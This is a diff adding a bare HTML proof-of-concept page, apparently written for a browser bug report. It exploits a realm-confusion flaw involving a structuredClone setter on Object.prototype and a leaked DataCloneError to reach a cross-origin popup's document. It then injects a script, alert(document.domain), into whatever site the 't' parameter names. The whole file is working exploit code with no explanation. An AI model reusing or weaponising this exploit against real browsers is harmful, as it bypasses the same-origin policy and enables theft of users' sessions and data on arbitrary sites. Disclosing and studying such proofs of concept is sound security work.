@@ -1,0 +1,58 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>PG-e minimal</title>
+<button id="go" style="font-size:28px;padding:24px">Tap</button>
+<pre id="log"></pre>
+<script>
+
+const Q = new URLSearchParams(location.search);
+if (!Q.has('blank')) {
+  const TARGET = Q.get('t') || 'https://example.com/';
+  const log = m => { document.getElementById('log').textContent += m + '\n'; };
+
+  document.getElementById('go').onclick = () => {
+    
+    const w = window.open(location.pathname + '?blank=1');
+
+    const t0 = setInterval(() => {
+      let ready = false;
+      try { ready = w.location.search === '?blank=1' && w.document.readyState === 'complete'; } catch (e) {}
+      if (!ready) return;
+      clearInterval(t0);
+
+   
+      const store = w.eval(
+        "Object.defineProperty(Object.prototype, '__pge', " +
+        "{ set: structuredClone, configurable: true });" +
+        "(function (v) { __pge = v; })");
+      const oldProto = w.DOMException.prototype;
+      for (let i = 0; i < 10; i++) { try { store(1); } catch (e) {} }   // cache the store handler
+      log('old realm ready, navigating popup to ' + TARGET);
+
+      w.location = TARGET;
+
+      let done = false;
+      const t1 = setInterval(() => {
+        if (done) return;
+        let ex = null;
+        try { store(function () {}); } catch (e) { ex = e; }
+        if (!ex || ex.name !== 'DataCloneError') return;              // access error: not there yet / not affected
+        const p = Object.getPrototypeOf(ex);
+        if (p === oldProto || p === DOMException.prototype) return;   // still the old realm
+        // The exception belongs to the navigated document's realm.
+        let VO = null;
+        for (let q = p; q; q = Object.getPrototypeOf(q)) VO = q.constructor;
+        let d;
+        try { d = VO.getOwnPropertyDescriptor(w, 'document').get.call(w); } catch (e) { log('tail: ' + e); return; }
+        if (!d || !d.documentElement || d.readyState === 'loading') return;
+        done = true; clearInterval(t1);
+        log('document of popup: ' + d.URL);
+        const s = d.createElement('script');
+        s.textContent = 'alert(document.domain)';
+        (d.head || d.documentElement).appendChild(s);
+      }, 100);
+    }, 50);
+  };
+}
+</script>
